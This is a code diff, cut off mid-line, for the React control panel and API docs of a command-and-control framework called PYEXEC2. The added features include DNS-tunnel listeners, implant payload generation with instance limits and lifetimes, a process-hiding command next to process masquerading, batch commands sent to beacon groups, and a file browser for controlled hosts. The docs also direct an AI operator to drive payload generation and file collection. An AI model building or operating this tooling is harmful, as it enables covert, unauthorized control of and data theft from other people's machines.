@@ -85,8 +85,6 @@ Content-Type: application/json
 - script.run                    参数 beacon_id, source
 - task.cancel                   参数 task_id
 - beacon.note                   参数 beacon_id, note
-- beacon.auto.set               设置单 Beacon 自动任务（兼容保留）
-- beacon.auto.run               立即启动自动任务序列
 - beacon.stash                  参数 beacon_id, stashed
 - group.create                  参数 name, beacon_ids, batch_tasks
 - group.update                  参数 group_id, name/beacon_ids/batch_tasks
@@ -94,7 +92,7 @@ Content-Type: application/json
 - group.batch_dispatch          参数 group_id, tasks
 - auto.global.set               设置所有 Beacon 上线时执行的全局自动命令
 - payload.generate              参数 listener_id, name, settings...
-- payload.generate_registration 生成注册载荷；参数 listener_id, max_instances, settings...
+- payload.generate_registration 生成注册载荷；参数 listener_id, max_instances, settings；max_instances 为正整数，最大 4294967295
 - payload.generate_onetime      生成一次性身份载荷；参数 listener_id, settings...
 - onboard.rules.list            查看上线校验规则
 - onboard.rules.add             添加上线校验规则
@@ -142,6 +140,7 @@ Content-Type: application/json
 - /p 载荷下载、/u 文件上传、/d 文件下载共用同一个数据面监听端口。
 - 数据面关闭时，载荷下载、文件上传、文件下载全部不可用；载荷生成也会被服务端拒绝。
 - 生成载荷或下发 file.collect / file.push 前，AI 应先调用 data_plane.get 检查 status=listening。
+- DNS 监听器创建时必须填写真实 DNS 域名；可选填写客户端使用的 DNS 解析器及端口。载荷会查询 <随机子域>.<dns_domain>，不再向 DNS 服务器的 IP 直接发送裸 UDP。
 - 数据面监听网卡、端口、public_host 由文件管理最下方全局设置控制。
 - 查看数据面：
   {"action":"data_plane.get","args":{}}
@@ -430,6 +429,17 @@ function Banner({ text, tone = 'info' }) {
   return <div className={`banner ${tone}`}>{text}</div>
 }
 
+function useConfirm() {
+  const [request, setRequest] = useState(null)
+  const confirm = useCallback((message) => new Promise(resolve => setRequest({ message, resolve })), [])
+  const answer = (value) => {
+    if (request?.resolve) request.resolve(value)
+    setRequest(null)
+  }
+  const modal = request ? <div className="modal-back" onClick={() => answer(false)}><div className="modal" onClick={e => e.stopPropagation()}><div className="modal-head"><div><div className="eyebrow">CONFIRM ACTION</div><h2>确认操作</h2><p className="micro">{request.message}</p></div></div><div className="modal-actions"><button className="ghost" onClick={() => answer(false)}>取消</button><button className="primary" onClick={() => answer(true)}>确认</button></div></div></div> : null
+  return [confirm, modal]
+}
+
 function Panel({ title, eyebrow, right, children, className = '' }) {
   return <section className={`panel ${className}`}>
     <div className="panel-head"><div>{eyebrow && <div className="eyebrow">{eyebrow}</div>}<h2>{title}</h2></div>{right}</div>
@@ -529,7 +539,7 @@ function ConfigGate({ children }) {
       <div className="connect-brand"><div className="brand-mark"><span>P</span><i /></div><div><strong>PYEXEC2</strong><small>SECURE LINK TERMINAL</small></div></div>
       <div className="eyebrow">LOCAL CLIENT / CONTROL LINK</div>
       <h1>建立控制链路</h1>
-      <p className="dim">Web 界面仅在本地客户端运行。输入服务端 IP、端口和 Human/AI Token，验证通过后才进入驾驶舱。</p>
+      <p className="dim">Web 界面仅在本地客户端运行。输入服务端 IP、端口和 Human Token，验证通过后才进入驾驶舱。</p>
       <div className="connect-fields">
         <label>协议<select value={scheme} onChange={e => setScheme(e.target.value)}><option value="http">HTTP</option><option value="https">HTTPS</option></select></label>
         <label>服务端 IP / 主机<input value={host} onChange={e => setHost(e.target.value)} placeholder="192.0.2.10" autoFocus /></label>
@@ -748,23 +758,23 @@ function Overview({ status, beacons, groups, globalAuto, tasks, listeners, appro
       {showStashed ? <div className="stashed-roster">
         <div className="stashed-head"><span>收纳区</span><small>{stashedBeacons.length} BEACONS</small></div>
         <div className="table">
-          <div className="tr th"><span>主机</span><span>用户名</span><span>回连IP</span><span>平台</span><span>协议</span><span>心跳间隔</span><span>状态</span><span>最后心跳</span><span>操作</span></div>
+          <div className="tr th"><span>主机</span><span>用户名</span><span>回连IP</span><span>平台</span><span>协议</span><span>心跳间隔</span><span>状态</span><span>首次上线</span><span>最后心跳</span><span>操作</span></div>
           {stashedBeacons.map(b => <div className="tr beac-row" key={b.id} role="button" tabIndex={0} onClick={() => openBeacon(b.id)} onKeyDown={e => e.key === 'Enter' && openBeacon(b.id)}>
             <span className="host-cell"><span className="host-line"><span>{b.hostname}</span></span>{b.note && <small>{b.note}</small>}</span>
             <span>{b.username || '—'}</span><span className="mono">{b.remote_ip || b.client_ip || '—'}</span><span>{b.platform}</span><span>{b.protocol}</span>
             <span className="mono">{b.heartbeat_interval != null ? `${Math.round(b.heartbeat_interval)}s` : '—'}</span>
-            <span><Status status={b.status} /></span><span className="mono" title={b.last_seen || ''}>{heartbeatAgo(b.last_seen)}</span>
+            <span><Status status={b.status} /></span><span className="mono" title={b.first_seen || ''}>{b.first_seen?.slice(0,16) || '—'}</span><span className="mono" title={b.last_seen || ''}>{heartbeatAgo(b.last_seen)}</span>
             <span className="row-actions"><button className="link" onClick={e => { e.stopPropagation(); openNote(b) }}>备注</button><button className="link" onClick={e => { e.stopPropagation(); setStash(b, false) }}>恢复</button></span>
           </div>)}
           {!stashedBeacons.length && <div className="empty">收纳区为空</div>}
         </div>
       </div> : <div className="table">
-        <div className="tr th"><span>主机</span><span>用户名</span><span>回连IP</span><span>平台</span><span>协议</span><span>心跳间隔</span><span>状态</span><span>最后心跳</span><span>操作</span></div>
+        <div className="tr th"><span>主机</span><span>用户名</span><span>回连IP</span><span>平台</span><span>协议</span><span>心跳间隔</span><span>状态</span><span>首次上线</span><span>最后心跳</span><span>操作</span></div>
         {visibleBeacons.map(b => <div className={`tr beac-row ${dragOverBeaconId === b.id ? 'drag-over' : ''}`} key={b.id} role="button" tabIndex={0} draggable onClick={() => openBeacon(b.id)} onKeyDown={e => e.key === 'Enter' && openBeacon(b.id)} onDragStart={e => { setDragBeaconId(b.id); e.dataTransfer.effectAllowed = 'move' }} onDragOver={e => { if (dragBeaconId) { e.preventDefault(); setDragOverBeaconId(b.id) } }} onDragLeave={() => setDragOverBeaconId('')} onDrop={e => { e.preventDefault(); if (dragBeaconId) reorderBeacon(dragBeaconId, b.id) }} onDragEnd={() => { setDragBeaconId(''); setDragOverBeaconId('') }}>
           <span className="host-cell"><span className="host-line"><span className="beacon-drag-handle" title="拖动调整显示顺序">⋮⋮</span><span>{b.hostname}</span></span>{b.note && <small>{b.note}</small>}</span>
           <span>{b.username || '—'}</span><span className="mono">{b.remote_ip || b.client_ip || '—'}</span><span>{b.platform}</span><span>{b.protocol}</span>
           <span className="mono">{b.heartbeat_interval != null ? `${Math.round(b.heartbeat_interval)}s` : '—'}</span>
-          <span><Status status={b.status} /></span><span className="mono" title={b.last_seen || ''}>{heartbeatAgo(b.last_seen)}</span>
+          <span><Status status={b.status} /></span><span className="mono" title={b.first_seen || ''}>{b.first_seen?.slice(0,16) || '—'}</span><span className="mono" title={b.last_seen || ''}>{heartbeatAgo(b.last_seen)}</span>
           <span className="row-actions"><button className="link" onClick={e => { e.stopPropagation(); openNote(b) }}>备注</button><button className="link" onClick={e => { e.stopPropagation(); setStash(b, true) }}>收纳</button></span>
         </div>)}
         {!visibleBeacons.length && <div className="empty">当前分组没有 Beacon。</div>}
@@ -776,11 +786,11 @@ function Overview({ status, beacons, groups, globalAuto, tasks, listeners, appro
         <div className="group-manager-inline">
           <div className="group-sidebar">
             <button className="primary" onClick={startNewGroup}>＋ 新建分组</button>
-            <div className="group-list">{groups.map(group => <button key={group.id} className={`group-row ${selectedGroupId === group.id ? 'active' : ''}`} onClick={() => loadGroupEditor(group)}><strong>{group.name}</strong><small>{group.beacon_ids?.length || 0} Beacons · {(group.batch_tasks || group.auto_tasks || []).length} Batch</small></button>)}{!groups.length && <div className="empty">还没有分组</div>}</div>
+            <div className="group-list">{groups.map(group => { const members = (group.beacon_ids || []).map(id => beacons.find(item => item.id === id)).filter(Boolean); const userNames = [...new Set(members.map(item => item.username).filter(Boolean))]; return <button key={group.id} className={`group-row ${selectedGroupId === group.id ? 'active' : ''}`} title={members.map(item => `${item.hostname} (${item.username || '—'})`).join('\n')} onClick={() => loadGroupEditor(group)}><strong>{group.name}</strong><small>{group.beacon_ids?.length || 0} Beacons · {(group.batch_tasks || group.auto_tasks || []).length} Batch</small>{userNames.length > 0 && <small className="group-users">用户：{userNames.join(', ')}</small>}</button> })}{!groups.length && <div className="empty">还没有分组</div>}</div>
           </div>
           <div className="group-editor">
             <label className="group-field">分组名称<input value={groupName} onChange={e => setGroupName(e.target.value)} placeholder="例如：生产区 / DMZ / 财务终端" /></label>
-            <div className="group-field"><span>加入分组的 Beacon</span><div className="group-beacon-picker">{beacons.filter(beacon => !beacon.stashed).map(beacon => <label key={beacon.id}><input type="checkbox" checked={groupBeaconIds.includes(beacon.id)} onChange={() => toggleGroupBeacon(beacon.id)} /><span className="group-beacon-label"><strong>{beacon.hostname}</strong><em>{beacon.note || '无备注'}</em></span><small>{beacon.platform} · {beacon.status}</small></label>)}</div></div>
+            <div className="group-field"><span>加入分组的 Beacon</span><div className="group-beacon-picker">{beacons.filter(beacon => !beacon.stashed).map(beacon => <label key={beacon.id}><input type="checkbox" checked={groupBeaconIds.includes(beacon.id)} onChange={() => toggleGroupBeacon(beacon.id)} /><span className="group-beacon-label"><strong>{beacon.hostname}</strong><em>{beacon.note || '无备注'}</em></span><small>用户名：{beacon.username || '—'} · {beacon.platform} · {beacon.status}</small></label>)}</div>{groupBeaconIds.length > 0 && <div className="group-selected-beacons"><div className="eyebrow">CURRENT MEMBERS / 当前成员</div><div className="table group-member-table"><div className="tr th"><span>主机</span><span>用户名</span><span>回连 IP</span><span>平台</span><span>状态</span></div>{groupBeaconIds.map(id => { const item = beacons.find(beacon => beacon.id === id); return item ? <div className="tr" key={id}><span>{item.hostname}</span><span><strong>{item.username || '—'}</strong></span><span className="mono">{item.remote_ip || item.client_ip || '—'}</span><span>{item.platform}</span><span><Status status={item.status} /></span></div> : null })}</div></div>}</div>
             <label className="group-field">批量下发命令（每行一条）<textarea value={groupBatchText} onChange={e => setGroupBatchText(e.target.value)} placeholder={"pwd\nls /tmp\nwhoami"} /></label>
             <div className="hint">分组只负责成员管理和手动批量下发；所有 Beacon 的自动命令在右侧统一设置。</div>
             {groupMsg && <div className="banner info">{groupMsg}</div>}
@@ -824,37 +834,47 @@ function Deployment({ protocols, listeners, refresh }) {
 }
 
 function Listeners({ protocols, listeners, refresh, embedded = false }) {
-  const [form, setForm] = useState({ protocol: 'udp', host: '0.0.0.0', port: 19000, public_host: '' })
+  const [confirm, confirmModal] = useConfirm()
+  const [form, setForm] = useState({ protocol: 'udp', host: '0.0.0.0', port: 19000, public_host: '', dns_domain: '', dns_resolver: '', dns_resolver_port: 53 })
   const [msg, setMsg] = useState('')
   const create = async (e) => {
     e.preventDefault()
-    try { await action('listener.create', { ...form, port: Number(form.port) }); setMsg('监听器已创建'); await refresh() } catch (err) { setMsg(err.message) }
+    try { await action('listener.create', { protocol: form.protocol, host: form.host, port: Number(form.port), public_host: form.public_host, options: form.protocol === 'dns' ? { dns_domain: form.dns_domain.trim(), dns_resolver: form.dns_resolver.trim(), dns_resolver_port: Number(form.dns_resolver_port || 53) } : {} }); setMsg('监听器已创建'); await refresh() } catch (err) { setMsg(err.message) }
   }
+  const generateTls = async () => {
+    setMsg('')
+    try {
+      const result = await action('tls.self_signed', { common_name: 'localhost' })
+      setMsg(`HTTPS 证书已生成 · ${result.cert} · SHA256 ${String(result.fingerprint_sha256 || '').slice(0, 16)}…`)
+    } catch (err) { setMsg(err.message) }
+  }
+
   const stop = async (id) => { try { await action('listener.stop', { listener_id: id }); await refresh() } catch (err) { setMsg(err.message) } }
   const start = async (id) => { try { await action('listener.start', { listener_id: id }); setMsg('监听器已启动'); await refresh() } catch (err) { setMsg(err.message) } }
   const restart = async (id) => { try { await action('listener.restart', { listener_id: id }); setMsg('监听器已重启'); await refresh() } catch (err) { setMsg(err.message) } }
   const remove = async (id) => {
-    if (!window.confirm('确认移除该监听器？')) return
+    if (!(await confirm('确认移除该监听器？'))) return
     try { await action('listener.remove', { listener_id: id }); setMsg('监听器已移除'); await refresh() } catch (err) { setMsg(err.message) }
   }
-  const body = <div className="two-col narrow-left">
+  const body = <><div className="two-col narrow-left">
     <Panel title="创建监听器" eyebrow="LISTENER FACTORY">
       <form className="form" onSubmit={create}>
         <label>协议<select value={form.protocol} onChange={e => setForm({ ...form, protocol: e.target.value })}>{protocols.filter(p => !p.disabled).map(p => <option key={p.protocol} value={p.protocol}>{p.protocol} — {p.name}</option>)}</select></label>
         <label>绑定地址<input value={form.host} onChange={e => setForm({ ...form, host: e.target.value })} /></label>
         <label>绑定端口<input type="number" value={form.port} onChange={e => setForm({ ...form, port: e.target.value })} /></label>
         <label>公网 / 回连地址<input value={form.public_host} onChange={e => setForm({ ...form, public_host: e.target.value })} placeholder="留空自动检测本机 IP" /></label>
-        <button className="primary">创建监听器</button>
+        {form.protocol === 'dns' && <><label>DNS 域名<input value={form.dns_domain} onChange={e => setForm({ ...form, dns_domain: e.target.value })} placeholder="例如 tunnel.example.com" /></label><label>客户端 DNS 解析器（可选）<input value={form.dns_resolver} onChange={e => setForm({ ...form, dns_resolver: e.target.value })} placeholder="留空使用系统 resolv.conf" /></label><label>DNS 解析器端口<input type="number" value={form.dns_resolver_port} onChange={e => setForm({ ...form, dns_resolver_port: e.target.value })} /></label></>}
+        <div className="quick-buttons"><button className="primary">创建监听器</button><button type="button" className="ghost" onClick={generateTls}>生成 HTTPS 自签名证书</button></div>
       </form>
     </Panel>
     <Panel title="已创建监听器" eyebrow="ACTIVE">
       <div className="table">
         <div className="tr th"><span>协议</span><span>绑定 → 回连</span><span>端口</span><span>状态</span><span>操作</span></div>
-        {listeners.map(l => <div className="tr" key={l.id}><span>{l.protocol}</span><span>{l.host} → {l.public_host}</span><span>{l.port}</span><span><Status status={l.status} /></span><span className="quick-buttons">{['stopped', 'failed'].includes(l.status) ? <button className="link" onClick={() => start(l.id)}>启动</button> : <><button className="link" onClick={() => restart(l.id)}>重启</button><button className="link danger" onClick={() => stop(l.id)}>停止</button></>}<button className="link danger" onClick={() => remove(l.id)}>移除</button></span></div>)}
+        {listeners.map(l => <div className="tr" key={l.id}><span>{l.protocol}{l.options?.dns_domain ? ` · ${l.options.dns_domain}` : ''}</span><span>{l.host} → {l.public_host}</span><span>{l.port}</span><span><Status status={l.status} /></span><span className="quick-buttons">{['stopped', 'failed'].includes(l.status) ? <button className="link" onClick={() => start(l.id)}>启动</button> : <><button className="link" onClick={() => restart(l.id)}>重启</button><button className="link danger" onClick={() => stop(l.id)}>停止</button></>}<button className="link danger" onClick={() => remove(l.id)}>移除</button></span></div>)}
         {!listeners.length && <div className="empty">暂无监听器</div>}
       </div>
     </Panel>
-  </div>
+  </div>{confirmModal}</>
   if (embedded) return <section className="overview-module"><div className="overview-module-head"><div><div className="eyebrow">TRANSPORT PLUGINS</div><h2>监听器</h2></div></div>{msg && <Banner text={msg} />}{body}</section>
   return <div className="page"><header className="page-head"><div><div className="eyebrow">TRANSPORT PLUGINS</div><h1>监听器</h1><p>协议插件创建监听器；协议与端口独立配置。</p></div></header>{msg && <Banner text={msg} />}{body}</div>
 }
@@ -952,6 +972,7 @@ function Payloads({ listeners, embedded = false }) {
   const [payloadType, setPayloadType] = useState('registration')
   const [maxInstances, setMaxInstances] = useState(3)
   const [name, setName] = useState('注册载荷')
+  const [ttlSeconds, setTtlSeconds] = useState(0)
   const [opts, setOpts] = useState({ fast_interval: 5, slow_interval: 30, finish_delay: 5, jitter: 0.2, max_concurrent_tasks: 8, fallback_after_seconds: 300 })
   const [generated, setGenerated] = useState(null)
   const [obfBusy, setObfBusy] = useState('')
@@ -966,7 +987,7 @@ function Payloads({ listeners, embedded = false }) {
     e.preventDefault()
     if (dataPlane.status !== 'listening') { setMsg('数据面监听服务未开启，请先在文件管理最下方开启监听'); return }
     try {
-      const base = { name, public_url: dataPlane.public_url || `http://${window.location.hostname}:${dataPlane.port || 61325}`, ...opts }
+      const base = { name, ttl_seconds: Number(ttlSeconds || 0), public_url: dataPlane.public_url || `http://${window.location.hostname}:${dataPlane.port || 61325}`, ...opts }
       let p
       if (payloadType === 'registration') p = await action('payload.generate_registration', { ...base, listener_id: listenerId, max_instances: Number(maxInstances || 3) })
       else p = await action('payload.generate_onetime', { ...base, listener_id: listenerId })
@@ -990,8 +1011,9 @@ function Payloads({ listeners, embedded = false }) {
       <form className="form" onSubmit={generate}>
         <label>载荷类型<select value={payloadType} onChange={e => { setPayloadType(e.target.value); setName(e.target.value === 'registration' ? '注册载荷' : '一次性身份载荷') }}><option value="registration">注册载荷（动态身份）</option><option value="onetime">一次性身份载荷（只能上线一次）</option></select></label>
         <label>正式载荷监听器<select value={listenerId} onChange={e => setListenerId(e.target.value)}>{listeners.map(l => <option value={l.id} key={l.id}>{l.protocol} / {l.public_host}:{l.port}</option>)}</select></label>
-        {payloadType === 'registration' && <label>最多注册实例数<input type="number" min="1" max="64" value={maxInstances} onChange={e => setMaxInstances(e.target.value)} /></label>}
+        {payloadType === 'registration' && <><label>最多注册实例数<input type="number" min="1" max="4294967295" value={maxInstances} onChange={e => setMaxInstances(e.target.value)} /></label><div className="hint">填写 1 到 4294967295 的正整数，不再提供无限注册选项。</div></>}
         <label>名称<input value={name} onChange={e => setName(e.target.value)} /></label>
+        <label>Payload 有效期(秒，0=无限)<input type="number" min="0" value={ttlSeconds} onChange={e => setTtlSeconds(e.target.value)} /></label>
         <div className="payload-options">
           <label>快速回连(s)<input type="number" step="0.5" value={opts.fast_interval} onChange={e => setOpts({ ...opts, fast_interval: e.target.value })} /></label>
           <label>缓慢回连(s)<input type="number" step="1" value={opts.slow_interval} onChange={e => setOpts({ ...opts, slow_interval: e.target.value })} title="空闲时的最大回连间隔，也决定任务最长等待时间" /></label>
@@ -1023,13 +1045,22 @@ function parseCommandLine(line) {
   let started = false
   for (let i = 0; i < line.length; i++) {
     const ch = line[i]
+    if (quote === '`') {
+      if (ch === '`') { quote = null; started = true } else { buf += ch }
+      continue
+    }
     if (escaped) { buf += ch; escaped = false; started = true; continue }
-    if (ch === '\\' && quote !== "'") { escaped = true; started = true; continue }
+    if (ch === '\\' && quote !== "'") {
+      const next = line[i + 1] || ''
+      if (next && !/\s|["'`]/.test(next)) { buf += ch; started = true; continue }
+      escaped = true; started = true; continue
+    }
     if (quote) {
       if (ch === quote) { quote = null; started = true } else { buf += ch }
       continue
     }
     if (ch === "'" || ch === '"') { quote = ch; started = true; continue }
+    if (ch === '`') { quote = '`'; started = true; continue }
     if (/\s/.test(ch)) {
       if (started) { tokens.push(buf); buf = ''; started = false }
       continue
@@ -1039,7 +1070,8 @@ function parseCommandLine(line) {
   if (escaped) buf += '\\'
   if (started) tokens.push(buf)
   const firstSpace = line.search(/\s/)
-  const rawRest = firstSpace >= 0 ? line.slice(firstSpace + 1) : ''
+  let rawRest = firstSpace >= 0 ? line.slice(firstSpace + 1) : ''
+  rawRest = rawRest.replace(/^\s*`([\s\S]*)`\s*$/, '$1')
   return { tokens, rawRest }
 }
 
@@ -1072,7 +1104,7 @@ function commandArgs(cmdline, defaultPath) {
     }
     return { cmd, args }
   }
-  if (['masquerade', 'lmasquerade', 'wmasquerade'].includes(cmd)) {
+  if (['masquerade', 'lmasquerade', 'wmasquerade', 'processhide', 'lprocesshide', 'wprocesshide'].includes(cmd)) {
     args.new_name = rawRest.trim()
     return { cmd, args }
   }
@@ -1115,10 +1147,17 @@ function commandArgs(cmdline, defaultPath) {
     return { cmd, args }
   }
   if (['cd', 'ls', 'cat', 'pwd', 'mkdir', 'rm', 'tail', 'tee', 'dd', 'df', 'free', 'sysinfo', 'ps', 'netstat', 'whoami', 'env'].includes(cmd)) {
-    args.path = rest[0] || defaultPath
-    if (cmd === 'tail') args.lines = Number(rest[1] || 20)
-    if (cmd === 'rm') args.recursive = rest.includes('-r') || rest.includes('--recursive')
-    if (cmd === 'dd') { args.op = rest[1] || 'read'; if (rest[2]) args.offset = Number(rest[2]); if (rest[3]) args.length = Number(rest[3]) }
+    const flags = rest.filter(token => token.startsWith('-'))
+    const positional = rest.filter(token => !token.startsWith('-'))
+    args.path = positional[0] || defaultPath
+    if (cmd === 'tail') {
+      const nIndex = rest.indexOf('-n')
+      const nValue = nIndex >= 0 ? rest[nIndex + 1] : rest.find(token => /^-\d+$/.test(token))?.slice(1)
+      args.lines = Number(nValue || 20)
+      args.path = positional[positional.length - 1] || defaultPath
+    }
+    if (cmd === 'rm') args.recursive = flags.includes('-r') || flags.includes('-R') || flags.includes('--recursive')
+    if (cmd === 'dd') { args.op = positional[0] || 'read'; if (positional[1]) args.offset = Number(positional[1]); if (positional[2]) args.length = Number(positional[2]) }
     return { cmd, args }
   }
   if (cmd === 'mv' || cmd === 'cp') {
@@ -1132,8 +1171,9 @@ function commandArgs(cmdline, defaultPath) {
     return { cmd, args }
   }
   if (['grep', 'lgrep', 'wgrep'].includes(cmd)) {
-    args.path = rest[0] || defaultPath
-    args.pattern = rest[1] || ''
+    const positional = rest.filter(token => !token.startsWith('-'))
+    args.pattern = positional[0] || ''
+    args.path = positional[1] || defaultPath
     args.ignore_case = rest.includes('-i')
     return { cmd, args }
   }
@@ -1172,6 +1212,7 @@ const COMMAND_HELP = {
   'upgrade': { args: '--url|--host --port --protocol [--token] [--key]', placeholder: '--host 10.0.0.5 --port 9001 --protocol tcp' },
   'fork': { args: '', placeholder: '' },
   'killbeacon': { args: '', placeholder: '' },
+  'processhide': { args: 'new_name', placeholder: 'systemd / svchost.exe' },
 }
 
 function blobToBase64(blob) {
@@ -1300,14 +1341,12 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
   const [beaconNote, setBeaconNote] = useState('')
   const [noteDirty, setNoteDirty] = useState(false)
   const [noteMsg, setNoteMsg] = useState('')
-  const [autoText, setAutoText] = useState('')
-  const [autoDirty, setAutoDirty] = useState(false)
-  const [autoMsg, setAutoMsg] = useState('')
-  const [autoBusy, setAutoBusy] = useState(false)
   const [upgradeForm, setUpgradeForm] = useState({ protocol: 'tcp', target: '', port: '', token: '', key: '' })
   const [protocolMsg, setProtocolMsg] = useState('')
   const [path, setPath] = useState('.')
   const [entries, setEntries] = useState([])
+  const [fileChildren, setFileChildren] = useState({})
+  const [expandedDirs, setExpandedDirs] = useState({})
   const [selectedFile, setSelectedFile] = useState(null)
   const [fileEdit, setFileEdit] = useState('')
   const [fileMode, setFileMode] = useState('view')
@@ -1391,7 +1430,6 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
       const info = await action('beacon.show', { beacon_id: beacon.id })
       setBeaconInfo(info)
       if (!noteDirty) setBeaconNote(info.note || '')
-      if (!autoDirty) setAutoText((info.auto_tasks || []).map(task => task.command || task.plugin).join('\n'))
       if (!settingsDirty) {
         const s = info.settings || {}
         setBeaconSettings({
@@ -1404,7 +1442,7 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
         })
       }
     } catch (err) { setSettingsMsg(err.message) }
-  }, [beacon.id, settingsDirty, noteDirty, autoDirty])
+  }, [beacon.id, settingsDirty, noteDirty])
   useEffect(() => { loadBeaconInfo(); const id = setInterval(loadBeaconInfo, 5000); return () => clearInterval(id) }, [loadBeaconInfo])
   const updateBeaconSetting = (key, value) => {
     setSettingsDirty(true)
@@ -1437,26 +1475,6 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
     } catch (err) { setNoteMsg(err.message) }
   }
 
-  const saveBeaconAuto = async () => {
-    setAutoMsg('')
-    setAutoBusy(true)
-    try {
-      await action('beacon.auto.set', { beacon_id: beacon.id, auto_tasks: autoTasksFromText(autoText), enabled: true })
-      setAutoDirty(false)
-      setAutoMsg('自动任务已保存，下次 Beacon 上线时按顺序执行')
-      await loadBeaconInfo()
-    } catch (err) { setAutoMsg(err.message) } finally { setAutoBusy(false) }
-  }
-
-  const runBeaconAuto = async () => {
-    setAutoMsg('')
-    setAutoBusy(true)
-    try {
-      const result = await action('beacon.auto.run', { beacon_id: beacon.id, auto_tasks: autoTasksFromText(autoText) })
-      setAutoMsg(`已开始串行执行 ${result.tasks} 条自动任务`)
-      await loadBeaconInfo()
-    } catch (err) { setAutoMsg(err.message) } finally { setAutoBusy(false) }
-  }
 
   const upgradeProtocol = async () => {
     const target = String(upgradeForm.target || '').trim()
@@ -1486,15 +1504,38 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
       if (task.timedOut) { setFileMsg(`等待超时 · 当前状态：${task.status || 'unknown'} · 请检查 Beacon 是否在线`)
       } else {
         const data = normalizeTaskData(task)
-        if (data.entries) { setEntries(data.entries); setPath(data.path || target); setFileMsg(data.truncated ? '目录已读取 · Beacon 已获取任务 · 结果按传输限制截断' : '目录已读取 · Beacon 已获取任务') }
+        if (data.entries) { setEntries(data.entries); setFileChildren({}); setExpandedDirs({}); setPath(data.path || target); setFileMsg(data.truncated ? '目录已读取 · Beacon 已获取任务 · 结果按传输限制截断' : '目录已读取 · Beacon 已获取任务') }
         else setFileMsg(task.output || task.error || '目录读取失败')
       }
     } catch (err) { setFileMsg(err.message) } finally { setBusy(false) }
   }, [beacon.id, path])
   useEffect(() => { if (tab === 'files' && !entries.length) loadDir('.') }, [tab])
 
+  const loadChildDir = async (target) => {
+    try {
+      const taskRecord = await action('file.list', { beacon_id: beacon.id, path: target })
+      const task = await waitTask(taskRecord.id, state => {
+        if (state.status === 'dispatched') setFileMsg(`Beacon 已获取任务 · 正在展开 ${target}…`)
+      })
+      if (task.timedOut) throw new Error(`展开目录等待超时：${taskRecord.id}`)
+      const data = normalizeTaskData(task)
+      if (!data.entries) throw new Error(task.output || task.error || '目录读取失败')
+      setFileChildren(prev => ({ ...prev, [target]: data.entries }))
+    } catch (err) { setFileMsg(err.message) }
+  }
+
+  const toggleDir = async (entry) => {
+    const target = entry.path
+    if (expandedDirs[target]) {
+      setExpandedDirs(prev => { const next = { ...prev }; delete next[target]; return next })
+      return
+    }
+    setExpandedDirs(prev => ({ ...prev, [target]: true }))
+    if (!fileChildren[target]) await loadChildDir(target)
+  }
+
   const openFile = async (entry) => {
-    if (entry.kind === 'dir') { await loadDir(entry.path); return }
+    if (entry.kind === 'dir') { await toggleDir(entry); return }
     setBusy(true); setFileMsg('')
     try {
       const taskRecord = await action('file.read', { beacon_id: beacon.id, path: entry.path, length: 4 * 1024 * 1024 })
@@ -1934,6 +1975,20 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
     setInput(cmdline)
     runCommand(cmdline)
   }
+  const treeRows = useMemo(() => {
+    const rows = []
+    const walk = (items, depth) => {
+      for (const item of items || []) {
+        rows.push({ ...item, _depth: depth })
+        if (item.kind === 'dir' && expandedDirs[item.path] && fileChildren[item.path]) {
+          walk(fileChildren[item.path], depth + 1)
+        }
+      }
+    }
+    walk(entries, 0)
+    return rows
+  }, [entries, fileChildren, expandedDirs])
+
   const visibleHistory = historyEntries.slice(0, 40)
 
   const controlPanel = (<>
@@ -2078,12 +2133,12 @@ function BeaconConsole({ beacon, plugins, listeners, onBack }) {
       <Panel title="文件浏览器" eyebrow="DIRECTORY" className="file-panel" right={<div className="quick-buttons"><button className="ghost" onClick={openCreateFile} disabled={busy}>＋ 新建文件</button><label className="file-upload">上传<input type="file" onChange={e => { const file = e.target.files?.[0]; e.target.value = ''; uploadToTarget(file) }} /></label><button className="ghost danger" onClick={openDeleteFile} disabled={!selectedFile?.path || busy}>删除</button><button className="ghost" onClick={() => loadDir(path)} disabled={busy}>刷新</button></div>}>
         <div className="path-row"><button className="ghost" onClick={() => loadDir(path === '/' ? '/' : path.split('/').slice(0, -1).join('/') || '/')}>↑</button><input value={path} onChange={e => setPath(e.target.value)} onKeyDown={e => e.key === 'Enter' && loadDir(path)} /><button className="ghost" onClick={() => loadDir(path)}>打开</button></div>
         <div className="file-list-head"><span></span><span>权限</span><span>用户</span><span>用户组</span><span>名称</span><span>大小</span><span>修改时间</span></div>
-        <div className="file-list">{entries.map(entry => <button key={entry.path || entry.name} className={`file-row ${selectedFile?.path === entry.path ? 'active' : ''}`} onClick={() => openFile(entry)}><span>{entry.kind === 'dir' ? '▸' : '·'}</span><span className="file-mode">{entry.mode || '—'}</span><span className="file-owner">{entry.owner ?? entry.uid ?? '—'}</span><span className="file-group">{entry.group ?? entry.gid ?? '—'}</span><span className="file-name">{entry.name}</span><span className="file-size">{entry.kind === 'dir' ? 'DIR' : `${entry.size} B`}</span><span className="file-time">{entry.mtime?.slice(5, 16) || '—'}</span></button>)}{!entries.length && <div className="empty">目录为空或尚未加载</div>}</div>
+        <div className="file-list">{treeRows.map(entry => <button key={entry.path || entry.name} className={`file-row ${selectedFile?.path === entry.path ? 'active' : ''}`} title={`完整名称：${entry.name}\n路径：${entry.path || entry.name}\n类型：${entry.kind}\n权限：${entry.mode || '—'}\n用户/组：${entry.owner ?? entry.uid ?? '—'} / ${entry.group ?? entry.gid ?? '—'}\n大小：${entry.kind === 'dir' ? 'DIR' : `${entry.size} B`}\n修改时间：${entry.mtime || '—'}`} aria-label={`${entry.name} ${entry.path || ''}`} style={{ paddingLeft: `${15 + entry._depth * 20}px` }} onClick={() => entry.kind === 'dir' ? toggleDir(entry) : openFile(entry)}><span className="file-expander">{entry.kind === 'dir' ? (expandedDirs[entry.path] ? '▾' : '▸') : '·'}</span><span className="file-mode">{entry.mode || '—'}</span><span className="file-owner">{entry.owner ?? entry.uid ?? '—'}</span><span className="file-group">{entry.group ?? entry.gid ?? '—'}</span><span className="file-name" title={`完整名称：${entry.name}\n路径：${entry.path || entry.name}\n类型：${entry.kind}\n权限：${entry.mode || '—'}\n用户/组：${entry.owner ?? entry.uid ?? '—'} / ${entry.group ?? entry.gid ?? '—'}\n大小：${entry.kind === 'dir' ? 'DIR' : `${entry.size} 